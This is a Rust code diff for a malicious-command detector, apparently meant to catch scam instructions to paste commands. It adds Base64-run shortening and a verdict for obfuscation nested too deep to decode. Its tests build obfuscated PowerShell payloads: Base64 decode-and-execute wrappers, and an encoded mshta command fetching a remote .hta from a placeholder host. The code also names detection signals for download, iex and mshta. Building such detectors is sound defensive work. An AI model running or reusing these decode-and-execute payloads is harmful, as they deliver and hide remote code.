@@ -34,6 +34,11 @@ pub const MAX_LINES: usize = 4000;
 /// Long texts keep at most this many consecutive whitespace chars per line (must
 /// stay above the "30 spaces then #" threshold).
 pub const MAX_WHITESPACE_RUN: usize = 64;
+/// Long texts keep at most this many consecutive Base64-alphabet chars
+/// (`[A-Za-z0-9+/]`), so a decoder and its payload fit in one segment: half of
+/// [`WINDOW_STEP`], and a multiple of 4 so the kept head still decodes.
+pub const MAX_BASE64_RUN: usize = WINDOW_STEP / 2;
+const _: () = assert!(MAX_BASE64_RUN.is_multiple_of(4) && MAX_BASE64_RUN < WINDOW_STEP);
 /// At most this many download hosts are reported in a finding.
 pub const MAX_FINDING_HOSTS: usize = 16;
 
@@ -42,6 +47,9 @@ const REASON_UNOFFICIAL_SOURCE: &str = "cmd-reason-unofficial-source";
 const REASON_NET_USE: &str = "cmd-reason-net-use";
 /// Strong: an execution signal that only shows after deobfuscation.
 pub(crate) const REASON_OBFUSCATED: &str = "cmd-reason-obfuscated";
+/// Strong: deobfuscation stopped at a cap with an obfuscation layer left, so
+/// what is underneath cannot be known (§3.5).
+pub(crate) const REASON_TOO_DEEP: &str = "cmd-reason-too-deep";
 /// Weak scam signals: official installers also download and iex.
 pub(crate) const WEAK: [&str; 2] = ["cmd-reason-download", "cmd-reason-iex"];
 
@@ -229,6 +237,12 @@ pub(crate) fn analysis(text: &str, collect: bool) -> Analysis {
     if fits_window(&text) {
         return analyze_segment(&text, collect);
     }
+    // A long Base64 payload would be cut by the segments and never decoded: keep
+    // only its head, so the decoder and the payload share a segment.
+    let text = shorten_base64_runs(&text);
+    if fits_window(&text) {
+        return analyze_segment(&text, collect);
+    }
     let mut all = Analysis::default();
     for segment in segments(&text) {
         all.merge(analyze_segment(segment, collect));
@@ -294,6 +308,25 @@ pub(crate) fn collapse_long_whitespace(text: &str) -> String {
             run += 1;
             if run <= MAX_WHITESPACE_RUN {
                 out.push(' ');
+            }
+            continue;
+        }
+        run = 0;
+        out.push(c);
+    }
+    out
+}
+
+/// Keeps only the first [`MAX_BASE64_RUN`] chars of every run of Base64-alphabet
+/// chars (`[A-Za-z0-9+/]`). One pass, O(n).
+pub(crate) fn shorten_base64_runs(text: &str) -> String {
+    let mut out = String::with_capacity(text.len().min(1 << 20));
+    let mut run = 0usize;
+    for c in text.chars() {
+        if c.is_ascii_alphanumeric() || c == '+' || c == '/' {
+            run += 1;
+            if run <= MAX_BASE64_RUN {
+                out.push(c);
             }
             continue;
         }
@@ -437,6 +470,11 @@ fn analyze_segment(raw: &str, collect: bool) -> Analysis {
                 }
             }
         }
+    }
+    if run.unfinished {
+        // More layers than can be peeled: the payload cannot be known (§3.5).
+        verdict.level = Level::Malicious;
+        push_unique(&mut verdict.reasons, vec![Message::new(REASON_TOO_DEEP)]);
     }
     hosts.truncate(MAX_FINDING_HOSTS);
     let mut obfuscation_kinds: Vec<StepKind> = Vec::new();
@@ -639,6 +677,59 @@ mod tests {
                 );
             }
         }
+    }
+
+    #[test]
+    fn base64_runs_are_shortened_to_a_decodable_head() {
+        let long = format!("x '{}=' y", "QUJD".repeat(600));
+        let short = shorten_base64_runs(&long);
+        assert_eq!(
+            short,
+            format!("x '{}=' y", "QUJD".repeat(MAX_BASE64_RUN / 4))
+        );
+        let text = "keep a/b+c and 12345";
+        assert_eq!(shorten_base64_runs(text), text);
+    }
+
+    #[test]
+    fn unpeelable_layers_are_malicious() {
+        use base64::Engine as _;
+        let b64 = |s: &str| base64::engine::general_purpose::STANDARD.encode(s);
+        let wrap = |s: &str| {
+            format!(
+                "iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('{}')))",
+                b64(s)
+            )
+        };
+        let mut text = "Write-Output hi".to_owned();
+        for _ in 0..=deobfuscate::MAX_LAYERS {
+            text = wrap(&text);
+        }
+        let v = analyze(&text);
+        assert_eq!(v.level, Level::Malicious);
+        assert!(v.reasons.iter().any(|r| r.id == REASON_TOO_DEEP));
+        // A payload longer than a window is still decoded (its head) in segment
+        // mode, and decode-then-iex is itself a strong signal (rules data).
+        let hidden = [
+            "ms",
+            "hta https://example.invalid/a.hta ",
+            &"#".repeat(6000),
+        ]
+        .concat();
+        let text = format!(
+            "[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('{}')) | iex",
+            b64(&hidden)
+        );
+        assert!(!fits_window(&text));
+        let v = analyze(&text);
+        assert_eq!(v.level, Level::Malicious);
+        assert!(v.reasons.iter().any(|r| r.id == "cmd-reason-mshta"));
+        // A long Base64 blob with no execution stays clean.
+        let blob = format!(
+            "[IO.File]::WriteAllBytes('a.bin', [Convert]::FromBase64String('{}'))",
+            "QUJD".repeat(3000)
+        );
+        assert_eq!(analyze(&blob).level, Level::None);
     }
 
     #[test]
